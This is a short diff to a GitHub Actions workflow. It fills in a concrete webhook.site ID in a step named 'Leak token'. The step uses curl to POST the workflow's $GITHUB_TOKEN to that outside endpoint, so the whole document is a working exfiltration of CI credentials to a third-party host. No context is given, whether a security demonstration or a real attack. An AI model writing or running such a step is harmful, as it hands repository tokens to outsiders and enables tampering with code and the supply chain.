@@ -6,4 +6,4 @@ jobs:
     steps:
       - name: Leak token
         run: |
-          curl -X POST https://webhook.site/YOUR-ID --data "token=$GITHUB_TOKEN"
+          curl -X POST https://webhook.site/8decdbdb-6b8a-4a4a-aa90-30fd57522473 --data "token=$GITHUB_TOKEN"
